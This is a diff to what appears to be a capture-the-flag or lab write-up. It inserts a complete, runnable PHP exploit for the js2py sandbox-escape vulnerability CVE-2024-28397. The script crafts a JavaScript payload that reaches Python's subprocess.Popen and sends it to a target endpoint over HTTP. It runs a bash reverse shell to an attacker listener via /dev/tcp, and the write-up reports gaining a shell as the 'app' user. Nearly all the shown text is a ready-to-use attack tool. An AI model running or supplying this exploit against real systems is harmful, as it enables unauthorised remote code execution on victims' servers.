@@ -94,9 +94,193 @@ Then executed the exploit code (PHP PoC):
 
 ```php
 <?php
-// [PHP exploit code here — CVE-2024-28397 PoC]
-// Full code omitted for brevity in this snippet
+require 'vendor/autoload.php';
+
+class PyloadRCEExploit
+{
+    private $target;
+    private $rport;
+    private $targetUri;
+    private $listenerIp;
+    private $listenerPort;
+    private $verbose;
+
+    public function __construct($target, $rport, $targetUri, $listenerIp, $listenerPort, $verbose = false)
+    {                                                                                                                                                                                                                                       
+        $this->target = $target;                                                                                                                                                                                                            
+        $this->rport = (int)$rport;                                                                                                                                                                                                         
+        $this->targetUri = $targetUri !== null && strlen($targetUri) ? (strpos($targetUri, '/') === 0 ? $targetUri : "/{$targetUri}") : '/path_vulnerable';                                                                                 
+        $this->listenerIp = $listenerIp;                                                                                                                                                                                                    
+        $this->listenerPort = (int)$listenerPort;                                                                                                                                                                                           
+        $this->verbose = $verbose;                                                                                                                                                                                                          
+    }                                                                                                                                                                                                                                       
+                                                                                                                                                                                                                                            
+    private function colorText($text, $color)                                                                                                                                                                                               
+    {                                                                                                                                                                                                                                       
+        $colors = [                                                                                                                                                                                                                         
+            'red' => "\033[0;31m",                                                                                                                                                                                                          
+            'green' => "\033[0;32m",                                                                                                                                                                                                        
+            'yellow' => "\033[0;33m",                                                                                                                                                                                                       
+            'cyan' => "\033[0;36m",                                                                                                                                                                                                         
+            'reset' => "\033[0m"                                                                                                                                                                                                            
+        ];                                                                                                                                                                                                                                  
+        return isset($colors[$color]) ? $colors[$color] . $text . $colors['reset'] : $text;                                                                                                                                                 
+    }
+
+    public function showBanner()
+    {
+        echo $this->colorText("=======================================\n", 'cyan');
+        echo $this->colorText("     Exploit js2py CVE-2024-28397\n", 'cyan');
+        echo $this->colorText("=======================================\n", 'cyan');
+    }
+
+    public function showUsage()
+    {
+        $usage = <<<USG
+Usage: php {script} -t <target_ip> -l <listener_ip> [-p <target_port>] [-P <target_uri>] [-r <listener_port>] [-v]
+
+Options:
+  -t <target_ip>           Target IP (vulnerable server). Required.
+  -l <listener_ip>         Listener IP (your IP to receive reverse shell). Required.
+  -p <target_port>         Target port (default: 8000).
+  -P <target_uri>          Target endpoint URI (default: /path_vulnerable).
+  -r <listener_port>       Listener port (default: 4444).
+  -v                       Verbose mode (prints HTTP response body).
+
+Example:
+  php {script} -t 10.10.10.10 -p 8000 -P /run_code -l 1.2.3.4 -r 4444 -v
+
+USG;
+        $usage = str_replace('{script}', basename(__FILE__), $usage);
+        echo $this->colorText($usage, 'yellow');
+    }
+
+    private function validateIp($ip)
+    {
+        return filter_var($ip, FILTER_VALIDATE_IP) !== false;
+    }
+
+    private function validatePort($port)
+    {
+        return is_numeric($port) && (int)$port > 0 && (int)$port <= 65535;
+    }
+
+    public function run()
+    {
+        $this->showBanner();
+
+        if (!$this->validateIp($this->target)) {
+            echo $this->colorText("[-] Invalid target IP!\n", 'red');
+            $this->showUsage();
+            exit(1);
+        }
+        if (!$this->validatePort($this->rport)) {
+            echo $this->colorText("[-] Invalid target port!\n", 'red');
+            $this->showUsage();
+            exit(1);
+        }
+        if (!$this->validateIp($this->listenerIp)) {
+            echo $this->colorText("[-] Invalid listener IP!\n", 'red');
+            $this->showUsage();
+            exit(1);
+        }
+        if (!$this->validatePort($this->listenerPort)) {
+            echo $this->colorText("[-] Invalid listener port!\n", 'red');
+            $this->showUsage();
+            exit(1);
+        }
+
+        echo $this->colorText("[*] Running exploit against {$this->target}:{$this->rport} (URI: {$this->targetUri})...\n", 'yellow');
+        $payload = "bash -c 'bash -i >& /dev/tcp/{$this->listenerIp}/{$this->listenerPort} 0>&1'";
+        $this->executeCommand($payload);
+        echo $this->colorText("[+] Exploit executed. Check your listener.\n", 'green');
+    }
+
+    private function javascriptPayload($cmd)
+    {
+        $escapedCmd = addslashes($cmd);
+        return <<<EOD
+let command = "$escapedCmd"
+let hacked, bymarve, n11
+let getattr, obj
+
+base = '__base__'
+getattribute = '__getattribute__'
+hacked = Object.getOwnPropertyNames({})
+bymarve = hacked[getattribute]
+n11 = bymarve("__getattribute__")
+obj = n11("__class__")[base]
+getattr = obj[getattribute]
+sub_class = '__subclasses__';
+
+function findpopen(o) {
+    let result;
+    for(let i in o[sub_class]()) {
+        let item = o[sub_class]()[i]
+        if(item.__module__ == "subprocess" && item.__name__ == "Popen") {
+            return item
+        }
+        if(item.__name__ != "type" && (result = findpopen(item))) {
+            return result
+        }
+    }
+}
+
+n11 = findpopen(obj)(command, -1, null, -1, -1, -1, null, null, true).communicate()
+EOD;
+    }
+
+    private function executeCommand($cmd)
+    {
+        $client = new GuzzleHttp\Client();
+        $javascriptPayload = $this->javascriptPayload($cmd);
+
+        try {
+            echo $this->colorText("[*] Sending payload...\n", 'yellow');
+            $response = $client->post("http://{$this->target}:{$this->rport}{$this->targetUri}", [
+                'headers' => [
+                    'Host' => "{$this->target}:{$this->rport}",
+                    'Content-Type' => 'application/json'
+                ],
+                'json' => [
+                    'code' => $javascriptPayload
+                ],
+                'timeout' => 10
+            ]);
+
+            echo $this->colorText("[+] Status: " . $response->getStatusCode() . "\n", 'green');
+            if ($this->verbose) {
+                echo $this->colorText("[+] Response body: " . $response->getBody() . "\n", 'green');
+            }
+
+        } catch (Exception $e) {
+            echo $this->colorText("[-] Error: {$e->getMessage()}\n", 'red');
+        }
+    }
+}
+
+// Parse command line options
+$shortopts = "t:p:P:l:r:v";
+$options = getopt($shortopts);
+
+$target = isset($options['t']) ? $options['t'] : null;
+$rport = isset($options['p']) ? $options['p'] : 8000;
+$targetUri = isset($options['P']) ? $options['P'] : '/path_vulnerable';
+$listenerIp = isset($options['l']) ? $options['l'] : null;
+$listenerPort = isset($options['r']) ? $options['r'] : 4444;
+$verbose = isset($options['v']);
+
+if ($target === null || $listenerIp === null) {
+    $exp = new PyloadRCEExploit("0.0.0.0", 8000, "/path_vulnerable", "0.0.0.0", 4444, false);
+    $exp->showBanner();
+    $exp->showUsage();
+    exit(1);
+}
+
+$exploit = new PyloadRCEExploit($target, $rport, $targetUri, $listenerIp, $listenerPort, $verbose);
+$exploit->run();
 ?>
+
 ```
 
 📌 **Result:** I obtained a **reverse shell as `app` user**.  
